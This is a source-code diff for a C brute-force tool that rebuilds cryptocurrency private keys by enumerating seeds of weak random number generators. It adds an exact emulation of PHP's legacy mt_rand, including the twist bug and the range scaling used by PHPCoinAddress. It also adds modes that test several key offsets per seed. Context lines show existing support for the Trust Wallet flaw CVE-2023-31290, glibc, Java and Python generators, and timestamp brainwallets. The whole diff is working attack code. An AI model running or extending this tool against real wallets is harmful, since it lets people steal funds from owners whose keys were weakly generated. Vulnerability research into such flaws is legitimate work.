@@ -56,10 +56,66 @@ static void mt_bytes(uint32_t seed, unsigned char *out, int n) {
     uint32_t mt[624]; int mti = 624; mt_init(mt, seed);
     for (int i = 0; i < n; i++) out[i] = (unsigned char)(mt_next(mt, &mti) >> 24);
 }
-/* PHP mt_rand(0,255): php_mt_rand() = mt_next() >> 1, then % 256. */
+/* PHP mt_rand(0,255) byte, exact for PHP 5.2.1-7.0.33 ("MT_RAND_PHP"):
+ * n = php_mt_rand()>>1; RAND_RANGE_BADSCALING -> 256*n/2^31 = n>>23. */
+/* Exact PHP mt_rand() consumption used by PHPCoinAddress (2013):
+ *   $privBin .= chr(mt_rand(0, $i ? 0xff : 0xfe));
+ * PHP 5.2.1-7.0.33 ("MT_RAND_PHP") has the twist bug that uses loBit(u)
+ * instead of loBit(v); PHP 7.1+ ("MT_RAND_MT19937") is the standard twist.
+ * The range mapping is the legacy BADSCALING formula (double math, exact
+ * here): old -> (255|256)*n/2^31 with n = out>>1; new -> out % 255 / out % 256.
+ */
+static inline uint32_t mt_temper(uint32_t y) {
+    y ^= y >> 11; y ^= (y << 7) & 0x9d2c5680u; y ^= (y << 15) & 0xefc60000u; y ^= y >> 18;
+    return y;
+}
+static void php_reload(uint32_t *mt, int old) {
+    uint32_t *p = mt;
+    for (int i = 624 - 397; i--; ++p) {
+        uint32_t m = p[397], u = p[0], v = p[1];
+        uint32_t mag = (old ? (0u - (u & 1u)) : (0u - (v & 1u))) & 0x9908b0dfu;
+        *p = m ^ (((u & 0x80000000u) | (v & 0x7fffffffu)) >> 1) ^ mag;
+    }
+    for (int i = 397; --i; ++p) {
+        uint32_t m = p[397 - 624], u = p[0], v = p[1];
+        uint32_t mag = (old ? (0u - (u & 1u)) : (0u - (v & 1u))) & 0x9908b0dfu;
+        *p = m ^ (((u & 0x80000000u) | (v & 0x7fffffffu)) >> 1) ^ mag;
+    }
+    {
+        uint32_t m = p[397 - 624], u = p[0], v = mt[0];
+        uint32_t mag = (old ? (0u - (u & 1u)) : (0u - (v & 1u))) & 0x9908b0dfu;
+        *p = m ^ (((u & 0x80000000u) | (v & 0x7fffffffu)) >> 1) ^ mag;
+    }
+}
+/* Fill n tempered 32-bit outputs of the PHP MT stream for `seed`. */
+static void php_s1_stream(uint32_t seed, uint32_t *out, int n, int old) {
+    uint32_t mt[624]; mt_init(mt, seed); php_reload(mt, old);
+    for (int i = 0; i < n; i++) {
+        if (i && i % 624 == 0) php_reload(mt, old);
+        out[i] = mt_temper(mt[i % 624]);
+    }
+}
+/* PHP mt_rand(0,255) normal byte, or mt_rand(0,254) for the first key byte. */
+static inline unsigned char php_map_byte(uint32_t s1, int special, int old) {
+    if (old) {
+        uint32_t v = s1 >> 1;
+        return (unsigned char)(special ? (((uint64_t)v * 255u) >> 31) : (v >> 23));
+    }
+    return (unsigned char)(special ? (s1 % 255u) : (s1 & 0xFFu));
+}
+/* 16/32-byte PHP entropy from mt_rand(0,255), PHP <=7.0 mapping. */
 static void php_bytes(uint32_t seed, unsigned char *out, int n) {
-    uint32_t mt[624]; int mti = 624; mt_init(mt, seed);
-    for (int i = 0; i < n; i++) out[i] = (unsigned char)((mt_next(mt, &mti) >> 1) & 0xFF);
+    uint32_t s1[64];
+    if (n > 64) n = 64;
+    php_s1_stream(seed, s1, n, 1);
+    for (int i = 0; i < n; i++) out[i] = php_map_byte(s1[i], 0, 1);
+}
+/* One PHPCoinAddress key at stream offset off (off is in mt_rand outputs). */
+static void php_key_at(uint32_t seed, int off, unsigned char *out, int old) {
+    uint32_t s1[512];
+    if (off < 0 || off + 32 > 512) { memset(out, 0, 32); return; }
+    php_s1_stream(seed, s1, off + 32, old);
+    for (int j = 0; j < 32; j++) out[j] = php_map_byte(s1[off + j], j == 0, old);
 }
 /* Trust Wallet extension (CVE-2023-31290): byte = mt_next() & 0xFF. */
 static void mt_bytes_low(uint32_t seed, unsigned char *out, int n) {
@@ -540,6 +596,22 @@ int main(int argc, char **argv) {
     int php31_big = is_php31 && strstr(argv[1], "31b") != NULL;
     int is_php = strncmp(argv[1], "php", 3) == 0 && !is_php31;
     int php_direct = is_php && strstr(argv[1], "direct") != NULL;
+    int php_direct_new = php_direct && strstr(argv[1], "directn") != NULL;
+    /* phpco / phpcon: PHPCoinAddress key at several 32-byte stream offsets. */
+    int is_phpco = strncmp(argv[1], "phpco", 5) == 0;
+    int phpco_new = is_phpco && argv[1][5] == 'n';
+    int mt_off = 0;
+    { const char *e = getenv("MT_OFF"); if (e && *e) mt_off = atoi(e); }
+    if (mt_off < 0) mt_off = 0;
+    if (mt_off > 480) mt_off = 480;
+    int phpco_n = 1;
+    if (is_phpco) {
+        const char *p = argv[1] + 5 + (phpco_new ? 1 : 0);
+        if (*p >= '0' && *p <= '9') phpco_n = atoi(p);
+        if (phpco_n < 1) phpco_n = 1;
+        if (mt_off + phpco_n * 32 > 512) phpco_n = (512 - mt_off) / 32;
+        if (phpco_n < 1) phpco_n = 1;
+    }
     int is_mtlow = strncmp(argv[1], "mtlow", 5) == 0;
     int mtlow_direct = is_mtlow && strstr(argv[1], "direct") != NULL;
     /* CPython random.seed(time()); common one-liner wallets. */
@@ -554,7 +626,7 @@ int main(int argc, char **argv) {
                  py_randint || py_random || py_directbe;
     int is39 = strncmp(argv[1], "bip39", 5) == 0 ||
                ((is_lcg || is_glibc || is_java || is_php || is_mtlow) &&
-                !(lcg_direct || glibc_direct || java_direct || php_direct || mtlow_direct));
+                !(lcg_direct || glibc_direct || java_direct || php_direct || is_phpco || mtlow_direct));
     /* sha256(<decimal timestamp>) style brainwallets: "shat", "shatd",
      * "shath" (hex form), "shathd" (double sha256 of hex form). */
     int is_shat = strcmp(argv[1], "shat") == 0;
@@ -581,7 +653,7 @@ int main(int argc, char **argv) {
     else if (!strcmp(argv[1], "md5r")) hkind = 7;
     else if (!strcmp(argv[1], "md5rh")) hkind = 8;
     int is_addrsha = strcmp(argv[1], "addrsha") == 0;
-    int is_simple = is_direct || is_mk || lcg_direct || glibc_direct || java_direct || php_direct || mtlow_direct;
+    int is_simple = is_direct || is_mk || lcg_direct || glibc_direct || java_direct || php_direct || is_phpco || mtlow_direct;
     uint64_t start = is_words ? 0 : strtoull(argv[2], 0, 0);
     uint64_t count = is_words ? 0 : strtoull(argv[3], 0, 0);
     int eb = (argc > 4) ? atoi(argv[4]) : 32;
@@ -795,12 +867,30 @@ int main(int argc, char **argv) {
                 done++;
                 continue;
             }
+            if (is_phpco) {
+                uint32_t s1[512];
+                int total = mt_off + phpco_n * 32;
+                if (total > 512) total = 512;
+                php_s1_stream(s, s1, total, !phpco_new);
+                for (int k = 0; k < phpco_n; k++) {
+                    int base = mt_off + k * 32;
+                    if (base + 32 > total) break;
+                    unsigned char kk[32];
+                    for (int j = 0; j < 32; j++)
+                        kk[j] = php_map_byte(s1[base + j], j == 0, !phpco_new);
+                    char tag[32];
+                    snprintf(tag, sizeof(tag), "%s%d", phpco_new ? "phpcon" : "phpco", k);
+                    check_priv(ctx, s, tag, kk);
+                }
+                done++;
+                continue;
+            }
             if (is_simple) {
                 const char *tag = "direct";
                 if (lcg_direct) { lcg_bytes(s, lcg_mult, lcg_vA, ent, 32); tag = lcg_vA ? "lcgA_direct" : "lcgB_direct"; }
                 else if (glibc_direct) { glibc_bytes(s, glibc_vA, ent, 32); tag = glibc_vA ? "glibcA_direct" : "glibcB_direct"; }
                 else if (java_direct) { java_bytes(s, ent, 32); tag = "java_direct"; }
-                else if (php_direct) { php_bytes(s, ent, 32); tag = "php_direct"; }
+                else if (php_direct) { php_key_at(s, mt_off, ent, !php_direct_new); tag = php_direct_new ? "php_directn" : "php_direct"; }
                 else if (mtlow_direct) { mt_bytes_low(s, ent, 32); tag = "mtlow_direct"; }
                 else mt_bytes(s, ent, 32);
                 if (is_direct) {
